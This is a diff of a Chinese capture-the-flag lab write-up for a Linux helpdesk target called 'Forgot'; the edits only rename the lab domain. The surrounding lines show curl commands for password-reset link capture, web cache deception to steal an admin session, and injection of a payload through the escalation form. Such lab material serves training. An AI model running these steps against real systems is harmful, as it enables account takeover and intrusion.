@@ -6,7 +6,7 @@
 
 Forgot 是一台以 Helpdesk 业务为入口的 Linux 靶机。公开入口为 HTTP 服务，后续通过真实 OpenSSH 取得普通用户权限，再利用目标上的 TensorFlow 2.6.3 不安全表达式解析路径完成容器内提权。
 
-本 Lab 使用单个 Linux Docker 目标。目标域名为 forgot.trytopwn.test，部署时应将它解析到当前 Lab 实例的内网地址。对外提供的服务只有 HTTP/80 和 SSH/22；Flask、MySQL 与 Varnish 管理接口不单独暴露。攻击机需要通过 Lab 网络访问目标，也需要在进行密码重置链接测试时提供一个目标可达的私网 HTTP 回调地址。
+本 Lab 使用单个 Linux Docker 目标。目标域名为 forgot.ttp，部署时应将它解析到当前 Lab 实例的内网地址。对外提供的服务只有 HTTP/80 和 SSH/22；Flask、MySQL 与 Varnish 管理接口不单独暴露。攻击机需要通过 Lab 网络访问目标，也需要在进行密码重置链接测试时提供一个目标可达的私网 HTTP 回调地址。
 
 正常业务包括公开 Helpdesk 页面、登录、密码恢复、用户工单、管理员审阅请求和管理员工单页面。应用中的两个后台访问流程彼此独立：密码重置访问器会访问待处理的重置链接；管理员审阅会话则登录管理账户并访问用户提交的审阅链接。后者经由 Varnish 访问 Flask，而不是绕过缓存直接连接后端。
 
@@ -21,7 +21,7 @@ Forgot 是一台以 Helpdesk 业务为入口的 Linux 靶机。公开入口为 H
 先访问 Helpdesk 首页并检查返回的 HTML。页面源码中存在一条迁移账户注释，给出一个有效的普通用户标识：
 
 ~~~bash
-$ curl -sS -H 'Host: forgot.trytopwn.test' http://<TARGET_IP>/ | grep -i 'Support migration account reference'
+$ curl -sS -H 'Host: forgot.ttp' http://<TARGET_IP>/ | grep -i 'Support migration account reference'
 <!-- Support migration account reference: robert-dev-10090 -->
 ~~~
 
@@ -61,7 +61,7 @@ Password reset link has been sent to user inbox. Please use the link to reset yo
 
 ~~~bash
 $ RESET_PATH='<从回调日志复制的 /reset?token=...>'
-$ curl -i -H 'Host: forgot.trytopwn.test' -X POST \
+$ curl -i -H 'Host: forgot.ttp' -X POST \
   --data-urlencode 'password=<NEW_PASSWORD>' \
   --data-urlencode 'confirm=<NEW_PASSWORD>' \
   "http://<TARGET_IP>$RESET_PATH"
@@ -78,7 +78,7 @@ Password updated
 
 ~~~bash
 $ curl -sS -c cookies.txt -b cookies.txt \
-  -H 'Host: forgot.trytopwn.test' \
+  -H 'Host: forgot.ttp' \
   --data-urlencode 'username=robert-dev-10090' \
   --data-urlencode 'password=<NEW_PASSWORD>' \
   -L "http://<TARGET_IP>/login" | grep 'Logged In As'
@@ -89,10 +89,10 @@ $ curl -sS -c cookies.txt -b cookies.txt \
 
 ~~~bash
 $ CACHE_SUFFIX=$(python3 -c 'import uuid; print(uuid.uuid4().hex)')
-$ CACHE_URL="http://forgot.trytopwn.test/admin_tickets/static/$CACHE_SUFFIX"
+$ CACHE_URL="http://forgot.ttp/admin_tickets/static/$CACHE_SUFFIX"
 
 $ curl -sS -b cookies.txt -c cookies.txt \
-  -H 'Host: forgot.trytopwn.test' \
+  -H 'Host: forgot.ttp' \
   --data-urlencode 'issue=Support portal question' \
   --data-urlencode "link=$CACHE_URL" \
   --data-urlencode 'reason=Please review this support request.' \
@@ -115,7 +115,7 @@ Your request has been queued for administrator review.
 
 ~~~bash
 $ curl -sS -D cache.headers -c admin.cookies \
-  -H 'Host: forgot.trytopwn.test' \
+  -H 'Host: forgot.ttp' \
   "http://<TARGET_IP>/admin_tickets/static/$CACHE_SUFFIX" \
   -o admin.html
 
@@ -132,7 +132,7 @@ $ grep -E 'Infrastructure access review|diego /' admin.html
 
 ~~~bash
 $ curl -sS -b admin.cookies \
-  -H 'Host: forgot.trytopwn.test' \
+  -H 'Host: forgot.ttp' \
   "http://<TARGET_IP>/admin_tickets" -o admin-tickets.html
 
 $ grep -E 'Infrastructure access review|diego /' admin-tickets.html
@@ -205,9 +205,9 @@ PAYLOAD
 
 ~~~bash
 $ curl -sS -b cookies.txt -c cookies.txt \
-  -H 'Host: forgot.trytopwn.test' \
+  -H 'Host: forgot.ttp' \
   --data-urlencode 'issue=Support portal question' \
-  --data-urlencode 'link=http://forgot.trytopwn.test/help' \
+  --data-urlencode 'link=http://forgot.ttp/help' \
   --data-urlencode "reason=$(cat root-probe.txt)" \
   -L "http://<TARGET_IP>/escalate" | grep -i 'queued for administrator review'
 Your request has been queued for administrator review.
